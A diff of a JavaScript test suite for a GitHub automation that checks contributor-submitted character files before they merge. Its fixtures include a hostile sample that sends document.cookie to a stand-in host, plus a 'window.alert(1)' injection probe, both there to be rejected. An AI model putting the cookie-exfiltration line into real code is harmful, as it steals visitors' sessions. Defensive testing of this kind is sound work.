@@ -1026,18 +791,17 @@ test("rule: a player's changes to their Ooga in the cast are refused with one no
   assert.match(notices(8)[0].body, /pull\/4\n[^\n]*pull\/7\n[^\n]*pull\/8\n/);
   assert.equal(notices(4)[0].body, told);
   assert.equal(f.sourcePr.state, "open");
-  assert.deepEqual(f.writes, []);
-  const maintainer = pacingFixture({ none: true });
+  const maintainer = submissionFixture();
   assert.ok(!await maintainer.coordinator.standaloneEvent({ pull_request: maintainer.sourcePr }));
   assert.equal(maintainer.intakeStatus().state, "success");
 });
 
 test("standalone branch updates check the player's changes and merge resolutions against the verified rock parent", async () => {
-  const { gh, path, sourceHead, files } = pacingFixture({ none: true });
+  const { gh, path, sourceHead, files } = submissionFixture();
   const api = gh.api, list = gh.list, rock = (await api("git/ref/heads/rock")).object.sha;
   const before = "e".repeat(40), merge = "c".repeat(40), side = "f".repeat(40), other = "src/characters/other.js";
   const inherited = Array.from({ length: 110 }, (_, i) => ({ filename: i ? `docs/${i}.md` : other, status: "modified" }));
-  const submission = { pr: 7, head: sourceHead, standalone: true };
+  const submission = { pr: 7, head: sourceHead };
   files.set(before, new Map(files.get(sourceHead)));
   files.set(side, files.get(rock));
   files.set(merge, new Map(files.get(sourceHead)));
@@ -1057,238 +821,6 @@ test("standalone branch updates check the player's changes and merge resolutions
   // The final tip is clean, but earlier conflict resolutions still get scanned.
   files.get(merge).set(path, { source: "window.alert(1)" });
   await assert.rejects(inspectSubmission(gh, submission, rock), CharacterRejection);
-});
-
-test("an owner's newer submission replaces their own queued version and reports what it replaced", async () => {
-  const f = pacingFixture();
-  await f.intake();
-  assert.equal(f.writes.length, 1);
-  const [entry] = f.entries();
-  assert.deepEqual([entry.pr, entry.head, entry.hash, entry.queuedAt, entry.versions], [7, f.sourceHead, digest(f.v2), new Date(NOW).toISOString(), { day: "2026-10-04", count: 2 }]);
-  assert.deepEqual(entry.replaced, [digest(renameBase.replace("lastCommit: 2", "lastCommit: 3"))]);
-  assert.equal(f.files.get(f.manual.head.sha).get(f.path).source, f.v2);
-  assert.equal(f.sourcePr.state, "closed");
-  assert.ok(f.comments.some((c) => c.number === 7 && c.body.includes("replace your earlier version from #6") && c.body.includes("version 2 of 3")));
-  assert.ok(f.comments.some((c) => c.number === 6 && c.body.includes("#7")));
-});
-
-test("past three versions a day a submission waits open for the next UTC day, then replaces the queued one", async () => {
-  const f = pacingFixture({ versions: { day: "2026-10-04", count: 3 } });
-  await f.intake();
-  assert.equal(f.writes.length, 0);
-  assert.equal(f.intakeStatus().state, "pending");
-  assert.match(f.intakeStatus().description, /Held until 00:00 UTC/);
-  assert.equal(f.sourcePr.state, "open");
-  assert.ok(f.comments.some((c) => c.number === 7 && c.body.includes("stays open")));
-  f.clock.now = Date.parse("2026-10-05T00:20:00Z");
-  await f.intake();
-  assert.equal(f.writes.length, 1);
-  assert.deepEqual(f.entries()[0].versions, { day: "2026-10-05", count: 1 });
-  assert.equal(f.sourcePr.state, "closed");
-});
-
-test("another account's queued version is never displaced, and the refusal is explained rather than thrown", async () => {
-  const f = pacingFixture({ author: OPERATORS[0].login });
-  await f.intake();
-  assert.equal(f.writes.length, 0);
-  assert.equal(f.intakeStatus().state, "failure");
-  assert.equal(f.sourcePr.state, "open");
-  assert.ok(f.comments.some((c) => c.number === 7 && c.body.includes("maintainer has to decide")));
-  assert.equal(f.entries()[0].pr, 6);
-});
-
-test("a new push to the same PR withdraws its stale version but keeps the day's count on every sweep", async () => {
-  const f = pacingFixture({ versions: { day: "2026-10-04", count: 3 }, queued: () => ({ pr: 7 }) });
-  const manifest = () => JSON.parse(f.files.get(f.manual.head.sha).get(manifestPath("manual")).source);
-  for (const minutes of [0, 20, 40]) {
-    f.clock.now = NOW + minutes * 60000;
-    await f.intake();
-    assert.equal(f.intakeStatus().state, "pending");
-    assert.match(f.intakeStatus().description, /Held until 00:00 UTC/);
-    assert.deepEqual(f.entries(), [], "a queued entry whose PR moved on would fail bundle validation");
-    assert.deepEqual(manifest().withdrawn[f.path].versions, { day: "2026-10-04", count: 3 });
-  }
-  assert.equal(f.writes.length, 1, "withdrawn once, then held without further writes");
-  assert.equal(f.sourcePr.state, "open");
-  f.clock.now = Date.parse("2026-10-05T00:20:00Z");
-  await f.intake();
-  assert.deepEqual([f.entries()[0].head, f.entries()[0].versions], [f.sourceHead, { day: "2026-10-05", count: 1 }]);
-  assert.equal(manifest().withdrawn, undefined, "yesterday's record is pruned as the version lands");
-});
-
-test("a held daily push crosses midnight without blocking the daily bundle", async () => {
-  const f = pacingFixture({ lane: "daily", versions: { day: "2026-10-04", count: 3 }, queued: () => ({ pr: 7 }) });
-  await f.intake();
-  assert.match(f.intakeStatus().description, /Held until 00:00 UTC/);
-  assert.deepEqual(f.entries(), []);
-  f.clock.now = Date.parse("2026-10-05T00:20:00Z");
-  await f.intake();
-  assert.deepEqual([f.entries()[0].head, f.entries()[0].lane, f.entries()[0].versions], [f.sourceHead, "daily", { day: "2026-10-05", count: 1 }]);
-  assert.equal(f.sourcePr.state, "closed");
-});
-
-test("a withdrawn version's bytes sent again keep its settle time, even the next day", async () => {
-  const queuedAt = "2026-10-03T22:00:00.000Z";
-  const f = pacingFixture({ versions: { day: "2026-10-03", count: 2 }, queuedAt, queued: ({ v2 }) => ({ pr: 7, hash: digest(v2) }) });
-  await f.intake();
-  assert.deepEqual([f.entries()[0].queuedAt, f.entries()[0].versions], [queuedAt, { day: "2026-10-03", count: 2 }]);
-});
-
-test("the newest withdrawn record counts, whichever lane holds it", async () => {
-  const f = pacingFixture({ none: true, records: ({ v1 }) => ({
-    daily: { pr: 7, head: "e".repeat(40), hash: digest(v1), queuedAt: "2026-10-04T01:00:00.000Z", versions: { day: "2026-10-04", count: 1 } },
-    manual: { pr: 7, head: "f".repeat(40), hash: digest(v1), queuedAt: "2026-10-04T09:00:00.000Z", versions: { day: "2026-10-04", count: 3 } } }) });
-  await f.intake();
-  assert.match(f.intakeStatus().description, /Held until 00:00 UTC/);
-  assert.deepEqual(f.entries(), []);
-});
-
-test("withdrawn records carry into the next bundle after the one holding them merges", async () => {
-  const f = pacingFixture({ none: true, merged: "manual", records: ({ v1, v2 }) => ({
-    manual: { pr: 6, head: "e".repeat(40), hash: digest(v1), replaced: [digest(v2)], queuedAt: "2026-10-03T09:00:00.000Z", versions: { day: "2026-10-03", count: 3 } } }) });
-  await f.intake();
-  assert.equal(f.intakeStatus().state, "failure", "the replaced version is still refused from the merged bundle's record");
-  assert.ok(f.comments.some((c) => c.number === 7 && c.body.includes("replaced by your newer version from #6")));
-  const opened = JSON.parse(f.files.get(f.bundle().head.sha).get(manifestPath("manual")).source);
-  assert.deepEqual([opened.entries, opened.withdrawn[f.path].pr], [[], 6]);
-});
-
-test("a version replaced by a withdrawn one is still refused, after midnight too", async () => {
-  const f = pacingFixture({ none: true, records: ({ v1, v2 }) => ({
-    manual: { pr: 6, head: "e".repeat(40), hash: digest(v1), replaced: [digest(v2)], queuedAt: "2026-10-03T09:00:00.000Z", versions: { day: "2026-10-03", count: 3 } } }) });
-  await f.intake();
-  assert.equal(f.intakeStatus().state, "failure");
-  assert.deepEqual(f.entries(), []);
-  assert.equal(f.writes.length, 0);
-  assert.ok(f.comments.some((c) => c.number === 7 && c.body.includes("replaced by your newer version from #6")));
-});
-
-test("the same bytes sent again from a new head take no daily slot and keep their settle time", async () => {
-  const queuedAt = "2026-10-04T02:00:00.000Z";
-  const f = pacingFixture({ versions: { day: "2026-10-04", count: 3 }, queuedAt, queued: ({ v2 }) => ({ hash: digest(v2) }) });
-  await f.intake();
-  const [entry] = f.entries();
-  assert.deepEqual([entry.pr, entry.queuedAt, entry.versions, entry.replaced], [7, queuedAt, { day: "2026-10-04", count: 3 }, undefined]);
-});
-
-test("a version already replaced never comes back over its replacement, from any head", async () => {
-  const f = pacingFixture({ queued: ({ v2 }) => ({ replaced: [digest(v2)] }) });
-  await f.intake();
-  assert.equal(f.writes.length, 0);
-  assert.equal(f.intakeStatus().state, "failure");
-  assert.equal(f.entries()[0].pr, 6);
-  assert.ok(f.comments.some((c) => c.number === 7 && c.body.includes("replaced by your newer version from #6")));
-});
-
-test("a manual bundle asks for review only once every version has sat unchanged for a day", async () => {
-  const f = pacingFixture();
-  await f.intake();
-  f.clock.now = NOW + 23 * 3600000;
-  await f.coordinator.intake({ pr: f.manual.number });
-  assert.equal(f.gate().state, "pending");
-  assert.match(f.gate().description, /Settling until 2026-10-05 12:00 UTC/);
-  f.clock.now = NOW + 24 * 3600000 + 1;
-  await f.coordinator.intake({ pr: f.manual.number });
-  assert.equal(f.gate().state, "pending", "settling never stands in for approval");
-  assert.match(f.gate().description, /approve this exact head/);
-  f.review(true);
-  await f.coordinator.intake({ pr: f.manual.number });
-  assert.equal(f.gate().state, "success");
-});
-
-test("a maintainer's approval of a manual bundle passes it while it still settles", async () => {
-  const f = pacingFixture();
-  await f.intake();
-  f.review(true);
-  f.clock.now = NOW + 23 * 3600000;
-  await f.coordinator.intake({ pr: f.manual.number });
-  assert.equal(f.gate().state, "success");
-});
-
-test("queued custom identities reserve defaults without executing source and require trusted provenance", async () => {
-  const repo = "example/land", bot = "private-app[bot]", head = "a".repeat(40), path = "src/characters/cave-name.js";
-  const source = 'throw new Error("Never execute me"); BL.characters.add({ handle: "cave-name", github: "owner", dress: { eyes(k, v) {} } });';
-  const entry = { pr: 7, head: "b".repeat(40), author: "owner", path, base: null, hash: digest(source), lane: "manual" };
-  const state = { version: 1, lane: "manual", openedOn: "2026-10-04", entries: [entry] };
-  const pr = { number: 8, state: "open", user: { login: bot }, head: { sha: head, ref: "automation/characters-manual-round", repo: { full_name: repo } },
-    base: { ref: "rock", repo: { full_name: repo } } };
-  let verified = true, savedSource = source;
-  const gh = { repo, list: async () => [pr, { ...pr, user: { login: "other" } }],
-    api: async (url) => {
-      if (url === "pulls/8") return pr;
-      if (url === `commits/${head}`) return { author: { login: bot }, commit: { verification: { verified } } };
-      throw new Error(`Unexpected API call ${url}`);
-    },
-    file: async (sha, filename) => {
-      assert.equal(sha, head);
-      if (filename === manifestPath("manual")) return { source: JSON.stringify(state) };
-      if (filename === path) return { source: savedSource };
-      throw new Error(`Unexpected queued file ${filename}`);
-    }
-  };
-  assert.deepEqual(await queuedCharacters(gh, bot), [{ path, base: null, character: { handle: "cave-name", github: "owner" } }]);
-  verified = false;
-  await assert.rejects(queuedCharacters(gh, bot));
-  verified = true; savedSource += "\n// changed after scanning\n";
-  await assert.rejects(queuedCharacters(gh, bot));
-});
-
-test("empty placeholders migrate to the scoped App without duplication, never merge empty, and reopen after merging", async () => {
-  let bot = BOT, unexpected = false;
-  const repo = "example/land", refs = new Map([["rock", "1".repeat(40)]]), files = new Map(), authors = new Map(), prs = [];
-  let sequence = 2, mergeCalls = 0;
-  const gh = {
-    repo,
-    list: async (path) => path.includes("state=closed") ? [] : prs.filter((pr) => pr.state === "open"),
-    tree: async () => new Map(),
-    file: async (sha, path) => files.get(`${sha}:${path}`) || null,
-    commit: async (branch, expected, additions) => {
-      assert.equal(refs.get(branch), expected);
-      const sha = String(sequence++).padStart(40, "0"); refs.set(branch, sha);
-      authors.set(sha, bot);
-      for (const file of additions) files.set(`${sha}:${file.path}`, { source: file.source, sha });
-      return sha;
-    },
-    api: async (path, method, data) => {
-      if (path.startsWith("git/ref/heads/")) { const sha = refs.get(decodeURIComponent(path.slice(14))); return sha ? { object: { sha } } : null; }
-      if (path === "git/refs") { refs.set(data.ref.slice(11), data.sha); return { object: { sha: data.sha } }; }
-      if (path === "pulls" && method === "POST") {
-        const pr = { number: prs.length + 1, state: "open", user: { login: bot }, head: { ref: data.head, sha: refs.get(data.head), repo: { full_name: repo } }, base: { ref: "rock", repo: { full_name: repo } } };
-        prs.push(pr); return pr;
-      }
-      if (/^pulls\/\d+$/.test(path)) {
-        const pr = prs.find((pr) => pr.number === Number(path.split("/")[1]));
-        pr.head.sha = refs.get(pr.head.ref); return pr;
-      }
-      if (path.startsWith("commits/")) return { author: { login: authors.get(path.slice(8)) }, commit: { verification: { verified: true } } };
-      if (path.startsWith("compare/")) {
-        const sha = path.split("...")[1], lane = files.has(`${sha}:${manifestPath("daily")}`) ? "daily" : "manual";
-        return { files: [{ filename: manifestPath(lane), status: "added" }, ...(unexpected ? [{ filename: "unsafe.js", status: "added" }] : [])] };
-      }
-      if (path.endsWith("/merge")) { mergeCalls++; throw new Error("Empty bundle must never merge"); }
-      throw new Error(`Unexpected API call ${path}`);
-    }
-  };
-  let coordinator = createCoordinator(gh, bot, () => new Date(NOW));
-  const daily = await coordinator.ensure("daily"), manual = await coordinator.ensure("manual");
-  assert.notEqual(daily.number, manual.number);
-  assert.equal((await coordinator.ensure("daily")).number, daily.number);
-  bot = "private-app[bot]";
-  coordinator = createCoordinator(gh, bot, () => new Date(NOW));
-  unexpected = true;
-  await assert.rejects(coordinator.ensure("daily"), /unexpected files/);
-  unexpected = false;
-  for (const lane of ["daily", "manual"]) {
-    const adopted = await coordinator.ensure(lane);
-    assert.equal(authors.get(adopted.head.sha), bot);
-  }
-  assert.equal(prs.length, 2);
-  await coordinator.mergeDaily();
-  assert.equal(mergeCalls, 0);
-  manual.state = "closed"; refs.set("rock", "f".repeat(40));
-  const nextManual = await coordinator.ensure("manual");
-  assert.notEqual(nextManual.number, manual.number);
-  assert.equal((await coordinator.ensure("daily")).number, daily.number);
 });
 
 test("confirmed aliases roll up across stats without increasing event totals or granting the alias an identity", () => {
@@ -1347,13 +879,28 @@ test("onboarding rejects bot aliases, unresolved identities, malformed dates and
   assert.throws(() => contributorRows({ ...snapshot(), meta: { org: "elsewhere", schema_version: 3 } }, NOW));
 });
 
-test("queued and just-merged custom characters reserve their handles and GitHub aliases against defaults", () => {
+test("rule: contributor sync recognizes only the merged rock PR for the push commit", async t => {
+  const sha = "c".repeat(40), other = "d".repeat(40), repo = "example/land";
+  const saved = process.env;
+  process.env = { ...saved, GITHUB_SHA: sha, GITHUB_REPOSITORY: repo, GITHUB_TOKEN: "test-token" };
+  t.after(() => { process.env = saved; });
+  const pr = { number: 12, base: { ref: "rock" }, merged_at: "2026-10-05T00:00:00Z", merge_commit_sha: sha };
+  const rows = [{ ...pr, merged_at: null }, { ...pr, merge_commit_sha: other }, { ...pr, base: { ref: "topic" } }];
+  t.mock.method(globalThis, "fetch", async url => {
+    assert.equal(url, `https://api.github.com/repos/${repo}/commits/${sha}/pulls?per_page=100`);
+    return Response.json(rows);
+  });
+  assert.equal(await mergedPull(), null);
+  rows.push(pr);
+  assert.deepEqual(await mergedPull(), pr);
+});
+
+test("just-merged custom characters reserve their handles and GitHub aliases against defaults", () => {
   const existing = [{ handle: "cave-name", github: "GitHub-Owner", look: { bald: true } }, { handle: "Another" }];
-  const pending = [{ path: "src/characters/queued-alias.js", base: null, character: { handle: "Queued-Alias", github: "Waiting-Owner" } }];
-  const rows = contributorRows(snapshot(person("github-owner"), person("CAVE-NAME"), person("another"), person("queued-alias"), person("waiting-owner"), person("new-ooga")), NOW);
-  const missing = missingCharacters(rows, existing, pending);
+  const rows = contributorRows(snapshot(person("github-owner"), person("CAVE-NAME"), person("another"), person("new-ooga")), NOW);
+  const missing = missingCharacters(rows, existing);
   assert.deepEqual(missing.map((row) => row.handle), ["new-ooga"]);
-  assert.equal(missingCharacters(rows, [...existing, ...missing], pending).length, 0);
+  assert.equal(missingCharacters(rows, [...existing, ...missing]).length, 0);
   const collected = [];
   runInNewContext(characterSource(missing[0]), { window: { BL: { characters: { add: (row) => collected.push(row) } } } });
   assert.equal(collected[0].handle, "new-ooga");
@@ -1365,26 +912,6 @@ test("queued and just-merged custom characters reserve their handles and GitHub 
   assert.deepEqual(retiredCharacters([alias, owner], sourceFor), [{ file: "harry.js", source }]);
   assert.deepEqual(retiredCharacters([alias], sourceFor), []);
   assert.deepEqual(retiredCharacters([alias, owner], () => source + "// Custom profile\n"), []);
-});
-
-test("queued additions retire only exact untouched generated defaults for their reserved identities", () => {
-  const source = characterSource({ handle: "new-ooga", joined: 1, lastCommit: 2 });
-  const entry = { path: "src/characters/new-ooga.js", base: null, character: { handle: "NEW-OOGA", github: "New-Ooga" } };
-  const sourceFor = (file) => file === "new-ooga.js" ? source : null;
-  assert.deepEqual(queuedDefaults([entry], sourceFor), [{ file: "new-ooga.js", source }]);
-  for (const other of [
-    { ...entry, base: "a".repeat(40) },
-    { ...entry, character: { handle: "another", github: "another-owner" } }
-  ]) assert.deepEqual(queuedDefaults([other], sourceFor), []);
-  // Intake can reserve an alias after a build generated its owner's default.
-  const alias = { ...entry, path: "src/characters/cave-name.js", character: { handle: "cave-name", github: "new-ooga" } };
-  assert.deepEqual(queuedDefaults([alias, entry], sourceFor), [{ file: "new-ooga.js", source }]);
-  assert.deepEqual(queuedDefaults([{ ...alias, base: "a".repeat(40) }], sourceFor), []);
-  assert.deepEqual(queuedDefaults([entry], (file) => file === "new-ooga.js" ? characterSource({ handle: "another", joined: 1, lastCommit: 2 }) : null), []);
-  for (const custom of [null, "not a character", source + "// Custom profile\n",
-    source.replace("lastCommit: 2", 'lastCommit: 2, look: { skin: "#123456" }')]) {
-    assert.deepEqual(queuedDefaults([entry], () => custom), []);
-  }
 });
 
 test("a single aliased profile gains github; explicit mappings and ambiguous batches are preserved", () => {
@@ -1582,7 +1109,7 @@ test("activity and public labels use the current owner login, never a reused per
 });
 
 // A small in-memory GitHub: commits with trees and ancestry, three-dot compares
-// from the merge base, signed bot commits, statuses and comments.
+// from the merge base, statuses and comments.
 const overrideFixture = () => {
   const repo = "example/land", bot = "private-app[bot]", char = (name) => `src/characters/${name}.js`;
   const custom = (handle, note = "") => `(() => {\n  "use strict";\n  const BL = window.BL;\n  BL.characters.add({\n    handle: "${handle}",\n    joined: 1,\n    lastCommit: 2,\n    dress: { crown(k, v) { v.set(0, 0, 0, k.P.black); } }\n  });\n})();\n${note}`;
@@ -1614,66 +1141,26 @@ const overrideFixture = () => {
   };
   const sources = {
     bad: 'BL.characters.add({ handle: "bad-actor", ...stolen }); fetch("https://example.invalid/" + document.cookie);',
-    natalieQueued: 'BL.characters.add({ handle: "natalievarty", handle: "someone-else" });',
-    tiffanyQueued: custom("tiffanyvarty", "// original boots\n"), held: custom("held"),
     natalie: custom("natalievarty", "// corrected jaw\n"), tiffany: custom("tiffanyvarty", "// corrected boots\n")
   };
-  const f = { repo, bot, char, custom, sources, commits, commit, blob, permission: { maint: "admin", natalievarty: "admin", tiffanyvarty: "admin", held: "admin" }, statuses: [], comments: new Map(), writes: [], calls: [], updates: [] };
+  const f = { char, custom, commit, permission: { maint: "admin" }, statuses: [], comments: new Map(), calls: [] };
   f.rock = commit([], { [char("kept")]: characterSource({ handle: "kept", joined: 1, lastCommit: 2 }), [char("bad-actor")]: sources.bad, "README.md": "readme\n" });
   // These old cast members can be restored even after their files have left rock.
-  commits.set(HOSTED_CAST, { tree: new Map(["kept", "bad-actor", "repaired", "natalievarty", "tiffanyvarty", "held"]
+  commits.set(HOSTED_CAST, { tree: new Map(["kept", "bad-actor", "repaired", "natalievarty", "tiffanyvarty"]
     .map((name) => [char(name), custom(name)])) });
-  const r0 = f.r0 = f.rock;
-  const source = (number, login, path, text) => {
-    const head = commit([r0], { [path]: text }, login, false);
-    return { number, state: "closed", merged_at: null, user: { login, type: "User" }, base: { ref: "rock", repo: { full_name: repo } }, head: { sha: head, ref: "patch-1", repo: { full_name: `${login}/land` } } };
-  };
-  const natalie = source(483, "natalievarty", char("natalievarty"), sources.natalieQueued), tiffany = source(484, "tiffanyvarty", char("tiffanyvarty"), sources.tiffanyQueued), held = source(9, "held", char("held"), sources.held);
-  const entry = (pr, text) => ({ pr: pr.number, head: pr.head.sha, author: pr.user.login, path: diff(r0, pr.head.sha)[0].filename, base: null, hash: digest(text), lane: "manual" });
-  f.entries = { natalie: entry(natalie, sources.natalieQueued), tiffany: entry(tiffany, sources.tiffanyQueued), held: entry(held, sources.held) };
-  const bundle = (number, lane, entries, files = {}) => {
-    const head = commit([r0], { ...files, [manifestPath(lane)]: JSON.stringify({ version: 1, lane, openedOn: "2026-11-03", entries }, null, 2) + "\n" });
-    return { number, state: "open", user: { login: bot, type: "Bot" }, base: { ref: "rock", repo: { full_name: repo } }, head: { sha: head, ref: `automation/characters-${lane}-round`, repo: { full_name: repo } } };
-  };
-  const manual = bundle(450, "manual", [f.entries.natalie, f.entries.tiffany, f.entries.held],
-    { [char("natalievarty")]: sources.natalieQueued, [char("tiffanyvarty")]: sources.tiffanyQueued, [char("held")]: sources.held });
+  const r0 = f.rock;
   const head = commit([r0], { [char("bad-actor")]: null, [char("natalievarty")]: sources.natalie, [char("tiffanyvarty")]: sources.tiffany }, "maint", false);
   const overridePr = (number, sha, start) => ({ number, start, state: "open", draft: false, merged_at: null, user: { login: "maint", id: 5, type: "User" },
     base: { ref: "rock", repo: { full_name: repo } }, head: { sha, ref: `character-override/pr-${number}`, repo: { full_name: repo } } });
   f.override = overridePr(600, head, r0);
-  f.prs = [manual, bundle(451, "daily", []), bundle(452, "rename", []), f.override, natalie, tiffany, held];
-  f.manual = manual;
+  f.prs = [f.override];
   const pull = (number) => f.prs.find((pr) => pr.number === number);
   // Another maintainer override branched from current rock.
   f.addOverride = (number, changes) => { const pr = overridePr(number, commit([f.rock], changes, "maint", false), f.rock); f.prs.push(pr); return pr; };
-  // A contributor revision, queued in the manual bundle by a signed bot commit.
-  f.enqueue = (number, login, path, text) => {
-    const pr = { number, state: "closed", merged_at: null, user: { login, type: "User" }, base: { ref: "rock", repo: { full_name: repo } },
-      head: { sha: commit([f.rock], { [path]: text }, login, false), ref: "patch-2", repo: { full_name: `${login}/land` } } };
-    f.prs.push(pr);
-    const current = commits.get(f.rock).tree.get(path);
-    const queued = { pr: number, head: pr.head.sha, author: login, path, base: current === undefined ? null : blob(current), hash: digest(text), lane: "manual" };
-    manual.head.sha = commit([manual.head.sha], { [path]: text, [manifestPath("manual")]: JSON.stringify({ version: 1, lane: "manual", openedOn: "2026-11-03", entries: [...f.manifest(), queued] }) });
-    return queued;
-  };
-  f.merge = (pr = f.override) => {
-    const merged = commit([f.rock, pr.head.sha], Object.fromEntries(diff(pr.start, pr.head.sha)
-      .map(({ filename }) => [filename, commits.get(pr.head.sha).tree.get(filename) ?? null])), "maint");
-    Object.assign(pr, { state: "closed", merged_at: "2026-11-07T00:00:00Z", merge_commit_sha: merged });
-    f.rock = merged;
-  };
   f.gh = { repo,
     tree: async (ref) => new Map([...commits.get(ref).tree].map(([path, text]) => [path, { sha: blob(text) }])),
     file: async (ref, path) => { const text = commits.get(ref).tree.get(path); return text === undefined ? null : { source: text, sha: blob(text) }; },
-    commit: async (branch, expected, additions, deletions, message) => {
-      const pr = f.prs.find((row) => row.head.ref === branch);
-      assert.equal(pr.head.sha, expected);
-      pr.head.sha = commit([expected], Object.fromEntries([...additions.map((file) => [file.path, file.source]), ...deletions.map((path) => [path, null])]));
-      f.writes.push({ branch, additions, deletions, message });
-      return pr.head.sha;
-    },
     list: async (url) => {
-      if (url === "pulls?state=open&base=rock") return f.prs.filter((pr) => pr.state === "open");
       if (/^issues\/\d+\/comments$/.test(url)) return f.comments.get(Number(url.split("/")[1])) || [];
       if (/^commits\/[a-f0-9]{40}\/statuses$/.test(url)) return f.statuses.filter((row) => row.sha === url.split("/")[1]).reverse();
       if (/^pulls\/\d+\/files$/.test(url)) { const pr = pull(Number(url.split("/")[1])); return diff(pr.start, pr.head.sha); }
@@ -1683,41 +1170,39 @@ const overrideFixture = () => {
     api: async (url, method = "GET", data) => {
       f.calls.push({ url, method });
       if (url === "git/ref/heads/rock") return { object: { sha: f.rock } };
-      if (/^pulls\/\d+$/.test(url)) { const pr = pull(Number(url.split("/")[1])); if (method === "PATCH") Object.assign(pr, data); return structuredClone(pr); }
-      if (/^pulls\/\d+\/update-branch$/.test(url)) { f.updates.push(url); return {}; }
+      if (/^pulls\/\d+$/.test(url) && method === "GET") return structuredClone(pull(Number(url.split("/")[1])));
       if (url.startsWith("collaborators/")) { const level = f.permission[decodeURIComponent(url.split("/")[1])] || "read"; return { permission: level, role_name: level }; }
       if (url.startsWith("compare/")) { const [a, b] = url.slice(8).split("..."); return compare(a, b); }
       if (url.startsWith("commits/")) {
         const sha = url.slice(8).split("?")[0], row = commits.get(sha);
         return { author: { login: row.author }, parents: row.parents.map((id) => ({ sha: id })), files: row.parents.length ? diff(row.parents[0], sha) : [], commit: { verification: { verified: row.verified } } };
       }
-      if (url.startsWith("statuses/")) { f.statuses.push({ sha: url.slice(9), ...data, creator: { login: f.statusCreator || bot } }); return {}; }
+      if (url.startsWith("statuses/")) { f.statuses.push({ sha: url.slice(9), ...data, creator: { login: bot } }); return {}; }
       if (/^issues\/\d+\/comments$/.test(url)) { const n = Number(url.split("/")[1]); f.comments.set(n, [...f.comments.get(n) || [], { user: { login: bot }, body: data.body }]); return {}; }
       throw new Error(`Unexpected request ${method} ${url}`);
     }
   };
-  f.coordinator = createCoordinator(f.gh, bot, () => new Date(NOW));
+  f.coordinator = createCoordinator(f.gh, bot);
   f.gate = (context = "Character intake") => f.statuses.filter((row) => row.sha === f.override.head.sha && row.context === context).at(-1);
-  f.manifest = () => JSON.parse(commits.get(manual.head.sha).tree.get(manifestPath("manual"))).entries;
+  f.inspectOverride = () => f.coordinator.standaloneEvent({ pull_request: f.override }, true);
   return f;
 };
 
-test("regression: ordinary PR checks bypass the writer queue only with complete current metadata and no queued work", async (t) => {
+test("regression: ordinary PR checks require complete current metadata without scanning open PRs", async (t) => {
   const fixture = () => {
     const f = overrideFixture();
     f.ordinary = f.addOverride(700, { "README.md": "updated readme\n" });
     f.ordinary.head.ref = "feature/readme";
-    f.inspect = () => f.coordinator.needsWriter(700);
+    f.inspect = () => f.coordinator.needsInspection(700);
     f.states = () => f.statuses.filter((row) => row.sha === f.ordinary.head.sha);
     return f;
   };
   await t.test("unrelated hostile custom code stays unread; only the two intake statuses are written", async () => {
-    const f = fixture(), file = f.gh.file;
-    f.gh.file = async (ref, path) => { assert.ok(path.startsWith(".github/character-bundles/")); return file(ref, path); };
+    const f = fixture();
+    f.gh.file = async () => assert.fail("unrelated sources must stay unread");
     assert.equal(await f.inspect(), false);
     for (const context of ["Character intake", "Character bundle safety"]) assert.equal(f.states().filter((row) => row.context === context).at(-1).state, "success");
     assert.ok(f.calls.filter((row) => row.method !== "GET").every((row) => row.url.startsWith("statuses/")));
-    assert.equal(f.writes.length + f.updates.length, 0);
   });
   await t.test("a comparison capped at 300 files is checked against the PR's own full file list", async () => {
     const capped = (extra) => {
@@ -1733,86 +1218,31 @@ test("regression: ordinary PR checks bypass the writer queue only with complete 
     const plain = capped([]);
     assert.equal(await plain.inspect(), false);
     for (const context of ["Character intake", "Character bundle safety"]) assert.equal(plain.states().filter((row) => row.context === context).at(-1).state, "success");
-    assert.equal(await capped([{ filename: "src/characters/late.js", status: "added" }]).inspect(), true, "a character file past the first 300 still uses the writer");
+    assert.equal(await capped([{ filename: "src/characters/late.js", status: "added" }]).inspect(), true, "a character file past the first 300 still gets inspected");
   });
-  await t.test("new and renamed character paths, existing queued entries, bundles and overrides still use the writer", async () => {
+  await t.test("new and renamed character paths and overrides still require full inspection", async () => {
     const f = fixture();
     f.ordinary.head.sha = f.commit([f.rock], { [f.char("new")]: f.custom("new") }, "maint", false);
     assert.equal(await f.inspect(), true);
-    assert.equal(await f.coordinator.needsWriter(f.manual.number), true);
-    assert.equal(await f.coordinator.needsWriter(f.override.number), true);
+    assert.equal(await f.coordinator.needsInspection(f.override.number), true);
     const api = f.gh.api;
     f.gh.api = async (url, ...args) => url.startsWith("compare/")
       ? { merge_base_commit: { sha: f.rock }, files: [{ filename: "retired.js", previous_filename: f.char("new"), status: "renamed" }] }
       : api(url, ...args);
     assert.equal(await f.inspect(), true, "moving a character out of the directory is still a character change");
-    const queued = fixture(), entries = queued.manifest();
-    entries[0].pr = 700;
-    queued.manual.head.sha = queued.commit([queued.manual.head.sha], { [manifestPath("manual")]: JSON.stringify({ version: 1, lane: "manual", openedOn: "2026-11-03", entries }) });
-    assert.equal(await queued.inspect(), true, "a source that restored its character files still needs queue inspection");
-    assert.ok(queued.states().every((row) => row.state === "pending"));
   });
-  await t.test("writers leave required intake and bundle statuses pending while deferred, including sweeps and overrides", async () => {
-    const f = fixture();
-    for (const pr of [f.manual, f.override, f.ordinary]) {
-      await f.coordinator.holdForWriter({ pull_request: { number: pr.number } });
-      for (const context of ["Character intake", "Character bundle safety"]) {
-        assert.equal(f.statuses.filter(row => row.sha === pr.head.sha && row.context === context).at(-1).state, "pending");
-      }
-    }
-    const count = f.statuses.length;
-    f.ordinary.state = "closed";
-    await f.coordinator.holdForWriter({ pull_request: { number: f.ordinary.number } });
-    assert.equal(f.statuses.length, count);
-    await f.coordinator.holdForWriter({});
-    const held = f.statuses.slice(count);
-    assert.equal(held.length, 6, "the three open automation bundles are held by a sweep");
-    assert.ok(held.every(row => row.state === "pending"));
-    assert.equal(f.writes.length + f.updates.length, 0, "holding a writer never mutates code or PRs");
-  });
-  await t.test("push signals hold only their open rock PRs and leave unrelated green bundles mergeable", async () => {
-    const f = fixture(), list = f.gh.list;
-    const contexts = ["Character intake", "Character bundle safety"];
-    for (const pr of f.prs.filter(pr => pr.head.ref.startsWith("automation/characters-"))) {
-      for (const context of contexts) f.statuses.push({ sha: pr.head.sha, context, state: "success" });
-    }
-    const green = structuredClone(f.statuses);
-    const run = { event: "push", head_branch: f.ordinary.head.ref, head_sha: f.ordinary.head.sha, head_repository: { full_name: f.repo } };
-    const closed = { ...f.ordinary, state: "closed", head: { sha: "closed" } };
-    const otherBase = { ...f.ordinary, base: { ref: "other" }, head: { sha: "other-base" } };
